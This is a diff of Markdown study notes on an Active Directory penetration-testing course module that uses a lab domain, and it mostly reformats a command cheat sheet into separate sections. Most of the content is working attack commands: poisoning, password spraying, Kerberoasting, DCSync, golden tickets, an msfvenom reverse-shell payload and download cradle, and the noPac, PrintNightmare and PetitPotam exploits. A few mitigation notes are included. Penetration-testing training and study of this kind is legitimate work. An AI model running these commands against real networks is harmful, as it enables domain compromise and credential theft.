@@ -16,10 +16,29 @@ The core Windows-domain module of the path. Framed around a running Inlanefreigh
 - **Named CVEs covered**: NoPac/SamAccountName spoofing (CVE-2021-42278/42287, rename a machine account to match a DC, get issued tickets as the DC), PrintNightmare (CVE-2021-34527/1675, print spooler RPC → arbitrary DLL load as SYSTEM), PetitPotam (CVE-2021-36942, unauthenticated MS-EFSRPC coercion of DC→attacker NTLM auth, relayed to AD CS web enrollment for a DC certificate → TGT → DCSync).
 
 ## Tools & Commands
-Full roster referenced across the module (who's who, from "Tools of the Trade"): **PowerView/SharpView** (AD object enum), **BloodHound/SharpHound/BloodHound.py** (attack-path graphing), **Kerbrute** (fast user enum + ASREProast via Kerberos pre-auth), **Impacket** (secretsdump, GetUserSPNs, psexec/wmiexec, ticketer, raiseChild, lookupsid...), **Responder/Inveigh/InveighZero** (LLMNR/NBT-NS poisoning, Linux/Windows), **rpcinfo/rpcclient/enum4linux(-ng)** (null-session SMB/RPC enum), **CrackMapExec** (the Swiss-army knife, spray, enum, exec, module system), **Rubeus** (all things Kerberos: roast, asreproast, golden, asktgt), **Hashcat** (offline cracking), **windapsearch/ldapsearch** (LDAP enum, incl. anonymous bind), **smbmap/Snaffler** (share content hunting), **LAPSToolkit** (LAPS delegation enum), **Mimikatz** (dcsync, golden ticket, SID history, credential dumping), **mssqlclient.py/PowerUpSQL** (SQL admin abuse → xp_cmdshell), **noPac.py / CVE-2021-1675.py / PetitPotam.py / ntlmrelayx.py / gettgtpkinit.py / getnthash.py** (the three bleeding-edge CVEs), **adidnsdump** (AD-integrated DNS zone dump over LDAP), **gpp-decrypt** (GPP cPassword decryption, AES key is public), **AD Explorer / PingCastle / Group3r / ADRecon** (auditing/reporting tools for the blue-team-facing deliverable side).
+Full roster referenced across the module (who's who, from "Tools of the Trade"):
+- **PowerView/SharpView**: AD object enumeration.
+- **BloodHound/SharpHound/BloodHound.py**: attack-path graphing.
+- **Kerbrute**: fast user enum + ASREPRoast via Kerberos pre-auth.
+- **Impacket**: secretsdump, GetUserSPNs, psexec/wmiexec, ticketer, raiseChild, lookupsid...
+- **Responder/Inveigh/InveighZero**: LLMNR/NBT-NS poisoning, Linux/Windows.
+- **rpcinfo/rpcclient/enum4linux(-ng)**: null-session SMB/RPC enum.
+- **CrackMapExec**: the Swiss-army knife, spray, enum, exec, module system.
+- **Rubeus**: all things Kerberos: roast, asreproast, golden, asktgt.
+- **Hashcat**: offline cracking.
+- **windapsearch/ldapsearch**: LDAP enum, incl. anonymous bind.
+- **smbmap/Snaffler**: share content hunting.
+- **LAPSToolkit**: LAPS delegation enum.
+- **Mimikatz**: dcsync, golden ticket, SID history, credential dumping.
+- **mssqlclient.py/PowerUpSQL**: SQL admin abuse → xp_cmdshell.
+- **noPac.py / CVE-2021-1675.py / PetitPotam.py / ntlmrelayx.py / gettgtpkinit.py / getnthash.py**: the three bleeding-edge CVEs.
+- **adidnsdump**: AD-integrated DNS zone dump over LDAP.
+- **gpp-decrypt**: GPP cPassword decryption, AES key is public.
+- **AD Explorer / PingCastle / Group3r / ADRecon**: auditing/reporting tools for the blue-team-facing deliverable side.
+
+### Initial Enumeration
 
 ```
-### Initial Enumeration
 nslookup ns1.inlanefreight.com
 sudo tcpdump -i ens224
 sudo responder -I ens224 -A                                      # passive analysis of LLMNR/NBT-NS/MDNS
@@ -28,16 +47,22 @@ sudo nmap -v -A -iL hosts.txt -oN /home/user/host-enum
 sudo git clone https://github.com/ropnop/kerbrute.git
 make help && sudo make all                                        # build kerbrute
 ./kerbrute_linux_amd64 userenum -d INLANEFREIGHT.LOCAL --dc 172.16.5.5 jsmith.txt -o kerb-results   # username enumeration via Kerberos pre-auth
+```
 
 ### LLMNR/NBT-NS Poisoning
+
+```
 responder -h
 hashcat -m 5600 forend_ntlmv2 /usr/share/wordlists/rockyou.txt    # crack a captured NTLMv2 hash
 Import-Module .\Inveigh.ps1                                        # Windows-based equivalent to Responder
 Invoke-Inveigh Y -NBNS Y -ConsoleOutput Y -FileOutput Y
 .\Inveigh.exe
 # Defensive: disable LLMNR via GPO, NBT-NS via registry (NetBT\Parameters\Interfaces) or startup script
+```
 
 ### Password Spraying & Password Policies
+
+```
 crackmapexec smb 172.16.5.5 -u avazquez -p Password123 --pass-pol    # enumerate password policy with creds
 rpcclient -U "" -N 172.16.5.5                                         # null session
 rpcclient $> querydominfo
@@ -59,16 +84,22 @@ sudo crackmapexec smb 172.16.5.5 -u avazquez -p Password123           # validate
 sudo crackmapexec smb --local-auth 172.16.5.0/24 -u administrator -H <hash>   # --local-auth = one attempt per host, avoid lockout
 Import-Module .\DomainPasswordSpray.ps1
 Invoke-DomainPasswordSpray -Password Welcome1 -OutFile spray_success -ErrorAction SilentlyContinue
+```
 
 ### Enumerating Security Controls
+
+```
 Get-MpComputerStatus                                                  # Defender AV status
 Get-AppLockerPolicy -Effective | select -ExpandProperty RuleCollections
 $ExecutionContext.SessionState.LanguageMode                           # PowerShell language mode (Full/Constrained)
 Find-LAPSDelegatedGroups                                               # LAPSToolkit
 Find-AdmPwdExtendedRights                                               # LAPSToolkit
 Get-LAPSComputers                                                       # LAPSToolkit
+```
 
 ### Credentialed Enumeration
+
+```
 xfreerdp /u:forend@inlanefreight.local /p:Klmcargo2 /v:172.16.5.25
 sudo crackmapexec smb 172.16.5.5 -u forend -p Klmcargo2 --users
 sudo crackmapexec smb 172.16.5.5 -u forend -p Klmcargo2 --groups
@@ -85,8 +116,11 @@ python3 windapsearch.py --dc-ip 172.16.5.5 -u inlanefreight\wley -p transporter@
 python3 windapsearch.py --dc-ip 172.16.5.5 -u inlanefreight\wley -p transporter@4 -PU       # recursive nested-permission search
 sudo bloodhound-python -u 'forend' -p 'Klmcargo2' -ns 172.16.5.5 -d inlanefreight.local -c all   # collect BloodHound data (Linux)
 .\SharpHound.exe -c All                                                                       # Windows collector; upload results to BloodHound GUI (neo4j)
+```
 
 ### Enumeration by Living Off the Land (PowerShell / PowerView / ActiveDirectory module)
+
+```
 Get-Module ; Get-ExecutionPolicy ; Get-ChildItem Env: ; Import-Module ActiveDirectory
 Get-ADDomain
 Get-ADUser -Filter {ServicePrincipalName -ne "$null"} -Properties ServicePrincipalName
@@ -108,13 +142,19 @@ Get-DomainUser -SPN -Properties samaccountname,ServicePrincipalName
 # Native/LOTL extras: wmic ntdomain/computersystem/process/useraccount/group/sysaccount; net/net1 user,group,localgroup;
 # dsquery user -name *admin*; qwinsta (other logged-in users); arp -a; route print; netsh advfirewall show allprofiles;
 # sc query windefend; PS v2 downgrade (powershell -version 2) evades Script Block Logging but the downgrade itself is logged (opsec caveat)
+```
 
 ### Transferring Files
+
+```
 sudo python3 -m http.server 8001
 "IEX(New-Object Net.WebClient).downloadString('http://172.16.5.222/SharpHound.exe')"
 impacket-smbserver -ip 172.16.5.x -smb2support -username user -password password shared /home/user
+```
 
 ### Kerberoasting
+
+```
 sudo python3 -m pip install .                                          # install Impacket
 GetUserSPNs.py -dc-ip 172.16.5.5 INLANEFREIGHT.LOCAL/mholliday                       # list SPN accounts
 GetUserSPNs.py ... -request                                                          # request ALL TGS tickets for offline cracking
@@ -138,8 +178,11 @@ sed 's/\$krb5tgs\$\(.*\):\(.*\)/\$krb5tgs\$23\$\*\1\*\$\2/' crack_file > sqldev_
 hashcat -m 13100 sqldev_tgs_hashcat /usr/share/wordlists/rockyou.txt
 # Cross-forest Kerberoasting: GetUserSPNs.py -request -target-domain FREIGHTLOGISTICS.LOCAL INLANEFREIGHT.LOCAL/wley
 #                              Rubeus.exe kerberoast /domain:FREIGHTLOGISTICS.LOCAL /user:mssqlsvc /nowrap
+```
 
 ### ACL Enumeration & Tactics
+
+```
 Find-InterestingDomainAcl
 Import-Module .\PowerView.ps1; $sid = Convert-NameToSid wley
 Get-DomainObjectACL -Identity * | ? {$_.SecurityIdentifier -eq $sid}
@@ -155,8 +198,11 @@ Set-DomainObject -Credential $Cred2 -Identity adunn -SET @{serviceprincipalname=
 Set-DomainObject -Credential $Cred2 -Identity adunn -Clear serviceprincipalname -Verbose                    # cleanup the fake SPN (BEFORE removing group membership!)
 Remove-DomainGroupMember -Identity "Help Desk Level 1" -Members 'damundsen' -Credential $Cred2 -Verbose      # cleanup group membership (AFTER, or you lose the rights to undo the SPN)
 ConvertFrom-SddlString                                                                                       # decode a raw SDDL string (detection: Event ID 5136)
+```
 
 ### DCSync
+
+```
 Get-DomainUser -Identity adunn | select samaccountname,objectsid,memberof,useraccountcontrol | fl
 $sid = "<user-sid>"; Get-ObjectAcl "DC=inlanefreight,DC=local" -ResolveGUIDs | ? {$_.SecurityIdentifier -eq $sid}  # confirm DCSync rights
 secretsdump.py -outputfile inlanefreight_hashes -just-dc INLANEFREIGHT/adunn@172.16.5.5 -use-vss
@@ -164,8 +210,11 @@ secretsdump.py ... -just-dc-ntlm / -just-dc-user <user> / -pwd-last-set / -histo
 mimikatz # lsadump::dcsync /domain:INLANEFREIGHT.LOCAL /user:INLANEFREIGHT\administrator
 # Reversible encryption (rare): a password stored with AllowReversiblePasswordEncryption shows up in cleartext in secretsdump output
 runas.exe /netonly /user:INLANEFREIGHT\adunn powershell.exe                                        # spawn a session as adunn before running Mimikatz DCSync
+```
 
 ### Privileged Access (lateral movement with valid creds)
+
+```
 Get-NetLocalGroupMember -ComputerName ACADEMY-EA-MS01 -GroupName "Remote Desktop Users"
 Get-NetLocalGroupMember -ComputerName ACADEMY-EA-MS01 -GroupName "Remote Management Users"
 $password = ConvertTo-SecureString "Klmcargo2" -AsPlainText -Force
@@ -181,22 +230,31 @@ SQL> xp_cmdshell whoami /priv
 # BloodHound edges to check directly: CanRDP, CanPSRemote, SQLAdmin
 # Cypher for WinRM access: MATCH p1=shortestPath((u1:User)-[r1:MemberOf*1..]->(g1:Group)) MATCH p2=(u1)-[:CanPSRemote*1..]->(c:Computer) RETURN p2
 # Cypher for SQL admin: swap CanPSRemote for SQLAdmin
+```
 
 ### Kerberos "Double Hop" Workarounds
+
+```
 klist                                                                                                # check cached tickets inside a WinRM session
 $Cred = New-Object System.Management.Automation.PSCredential('INLANEFREIGHT\backupadm', $SecPassword)
 Get-DomainUser -spn -Credential $Cred | select samaccountname                                        # pass creds explicitly to every PowerView call
 Register-PSSessionConfiguration -Name backupadmsess -RunAsCredential inlanefreight\backupadm         # GUI/RDP only; needs WinRM restart after
 Enter-PSSession -ComputerName DEV01 -Credential INLANEFREIGHT\backupadm -ConfigurationName backupadmsess
+```
 
 ### NoPac (CVE-2021-42278 / CVE-2021-42287, Sam_The_Admin)
+
+```
 sudo git clone https://github.com/Ridter/noPac.git
 sudo python3 scanner.py inlanefreight.local/forend:Klmcargo2 -dc-ip 172.16.5.5 -use-ldap   # check vulnerability + ms-DS-MachineAccountQuota
 sudo python3 noPac.py INLANEFREIGHT.LOCAL/forend:Klmcargo2 -dc-ip 172.16.5.5 -dc-host ACADEMY-EA-DC01 -shell --impersonate administrator -use-ldap   # SYSTEM shell (smbexec-based, noisy/AV-visible)
 sudo python3 noPac.py ... -dump -just-dc-user INLANEFREIGHT/administrator                   # DCSync via noPac
 # Mitigation: set ms-DS-MachineAccountQuota to 0 (also blocks RBCD setup)
+```
 
 ### PrintNightmare (CVE-2021-1675 / CVE-2021-34527)
+
+```
 git clone https://github.com/cube0x0/CVE-2021-1675.git
 pip3 uninstall impacket; git clone https://github.com/cube0x0/impacket; cd impacket; python3 ./setup.py install   # exploit-specific Impacket fork required
 rpcdump.py @172.16.5.5 | egrep 'MS-RPRN|MS-PAR'                                               # confirm print spooler RPC exposed
@@ -204,8 +262,11 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.129.202.111 LPORT=8080 
 sudo smbserver.py -smb2support CompData /path/to/backupscript.dll
 # start msf multi/handler matching the payload first
 sudo python3 CVE-2021-1675.py inlanefreight.local/<user>:<pass>@172.16.5.5 '\\10.129.202.111\CompData\backupscript.dll'
+```
 
 ### PetitPotam (MS-EFSRPC forced authentication -> AD CS relay)
+
+```
 sudo ntlmrelayx.py -debug -smb2support --target http://ACADEMY-EA-CA01.INLANEFREIGHT.LOCAL/certsrv/certfnsh.asp --adcs --template DomainController
 git clone https://github.com/topotam/PetitPotam.git
 python3 PetitPotam.py <attack-host-ip> <target-dc-ip>                                         # force the DC to authenticate to you (EfsRpcOpenFileRaw)
@@ -217,8 +278,11 @@ python /opt/PKINITtools/getnthash.py -key <as-rep-enc-key> INLANEFREIGHT.LOCAL/A
 .\Rubeus.exe asktgt /user:ACADEMY-EA-DC01$ /certificate:<base64> /ptt                           # Windows-side pass-the-ticket using the cert
 mimikatz # lsadump::dcsync /user:inlanefreight\krbtgt
 # Mitigation: patch CVE-2021-36942, Extended Protection for Authentication + Require SSL on CA web enrollment, disable NTLM on DCs/AD CS
+```
 
 ### Miscellaneous Misconfigurations
+
+```
 Import-Module .\SecurityAssessment.ps1
 Get-SpoolStatus -ComputerName ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL                              # check for Printer Bug / PrintNightmare exposure
 adidnsdump -u inlanefreight\forend ldap://172.16.5.5                                           # dump AD-integrated DNS zone over LDAP
@@ -231,8 +295,11 @@ ls \\academy-ea-dc01\SYSVOL\INLANEFREIGHT.LOCAL\scripts                         
 # Printer Bug: MS-RPRN RpcOpenPrinter/RpcRemoteFindFirstPrinterChangeNotificationEx forces spooler (SYSTEM) to auth to attacker -> relay to LDAP for DCSync rights or RBCD
 # MS14-068: forged PAC accepted as legit by old/unpatched KDCs -> fake Domain Admin membership (patching is the only fix; see HTB box Mantis)
 # LDAP creds sniffing: apps/printers with LDAP test-connection features can be pointed at attacker IP + nc listener on 389 to catch cleartext creds
+```
 
 ### Group Policy Enumeration & Attacks
+
+```
 gpp-decrypt <encrypted-cpassword>                                                                # decrypt a Group Policy Preference password (cPassword; AES key is public, MS14-025)
 crackmapexec smb -L | grep gpp                                                                  # list GPP-related CME modules
 crackmapexec smb 172.16.5.5 -u forend -p Klmcargo2 -M gpp_autologin                              # find GPP-stored autologon creds (Registry.xml, never patched/blocked)
@@ -242,15 +309,21 @@ $sid = Convert-NameToSid "Domain Users"
 Get-DomainGPO | Get-ObjectAcl | ?{$_.SecurityIdentifier -eq $sid}                                # find GPOs a broad group can modify
 Get-GPO -Guid <guid>                                                                              # resolve GPO GUID (from ACL/BloodHound) to a display name
 # SharpGPOAbuse: add local admin / immediate scheduled task / malicious startup script to hosts under a controllable GPO's linked OU -- target narrowly, never blast a 1000-computer OU
+```
 
 ### ASREPRoasting
+
+```
 Get-DomainUser -PreauthNotRequired | select samaccountname,userprincipalname,useraccountcontrol | fl   # find DONT_REQ_PREAUTH accounts
 .\Rubeus.exe asreproast /user:mmorgan /nowrap /format:hashcat
 hashcat -m 18200 ilfreight_asrep /usr/share/wordlists/rockyou.txt
 kerbrute userenum -d inlanefreight.local --dc 172.16.5.5 /opt/jsmith.txt                          # kerbrute also flags ASREP-roastable users automatically
 GetNPUsers.py INLANEFREIGHT.LOCAL/ -dc-ip 172.16.5.5 -no-pass -usersfile valid_ad_users           # Impacket equivalent, bulk against a user list
+```
 
 ### Domain Trusts Primer
+
+```
 Import-Module activedirectory; Get-ADTrust -Filter *
 Import-Module .\PowerView.ps1
 Get-DomainTrust / Get-DomainTrustMapping
@@ -259,8 +332,11 @@ netdom query /domain:inlanefreight.local trust
 netdom query /domain:inlanefreight.local dc
 netdom query /domain:inlanefreight.local workstation
 # BloodHound pre-built query: "Map Domain Trusts"
+```
 
 ### Trust Relationships - Child > Parent (Windows, ExtraSids/Golden Ticket)
+
+```
 mimikatz # lsadump::dcsync /user:LOGISTICS\krbtgt                                                # get child domain's krbtgt hash (after compromising the child DA)
 Get-DomainSID
 Get-DomainGroup -Domain INLANEFREIGHT.LOCAL -Identity "Enterprise Admins" | select distinguishedname,objectsid
@@ -269,8 +345,11 @@ mimikatz # kerberos::golden /user:hacker /domain:LOGISTICS.INLANEFREIGHT.LOCAL /
 .\Rubeus.exe golden /rc4:<krbtgt-hash> /domain:LOGISTICS.INLANEFREIGHT.LOCAL /sid:<child-sid> /sids:<parent-ea-sid> /user:hacker /ptt
 klist                                                                                              # confirm forged ticket in memory
 mimikatz # lsadump::dcsync /user:INLANEFREIGHT\lab_adm                                            # confirm parent-domain DCSync now works
+```
 
 ### Trust Relationships - Child > Parent (Linux)
+
+```
 secretsdump.py logistics.inlanefreight.local/htb-student_adm@172.16.5.240 -just-dc-user LOGISTICS/krbtgt
 lookupsid.py logistics.inlanefreight.local/htb-student_adm@172.16.5.240                           # SID brute forcing
 lookupsid.py ... | grep "Domain SID"
@@ -279,8 +358,11 @@ ticketer.py -nthash <krbtgt-hash> -domain LOGISTICS.INLANEFREIGHT.LOCAL -domain-
 export KRB5CCNAME=hacker.ccache
 psexec.py LOGISTICS.INLANEFREIGHT.LOCAL/hacker@academy-ea-dc01.inlanefreight.local -k -no-pass -target-ip 172.16.5.5
 raiseChild.py -target-exec 172.16.5.5 LOGISTICS.INLANEFREIGHT.LOCAL/htb-student_adm                # Impacket's full automated child->parent escalation (understand the manual steps before trusting this on a client engagement)
+```
 
 ### Trust Relationships - Cross-Forest (bidirectional forest trust)
+
+```
 Get-DomainUser -SPN -Domain FREIGHTLOGISTICS.LOCAL | select SamAccountName
 Get-DomainUser -Domain FREIGHTLOGISTICS.LOCAL -Identity mssqlsvc | select samaccountname,memberof
 .\Rubeus.exe kerberoast /domain:FREIGHTLOGISTICS.LOCAL /user:mssqlsvc /nowrap
@@ -291,8 +373,11 @@ GetUserSPNs.py -request -target-domain FREIGHTLOGISTICS.LOCAL INLANEFREIGHT.LOCA
 bloodhound-python -d INLANEFREIGHT.LOCAL -dc ACADEMY-EA-DC01 -c All -u forend -p Klmcargo2        # run once per domain/forest (edit /etc/resolv.conf to point at each DC first)
 zip -r ilfreight_bh.zip *.json                                                                     # package BloodHound collection for upload to the GUI
 # "Users with Foreign Domain Group Membership" pre-built BloodHound query (needs both domains' data ingested)
+```
 
 ### Auditing / Hardening-Facing Tools
+
+```
 # AD Explorer (Sysinternals): File > Create Snapshot -- offline browsable AD DB snapshot, before/after comparison
 PingCastle.exe --help
 PingCastle.exe                                                                                    # interactive TUI; option 1 = healthcheck (CMMI-based maturity score + report)
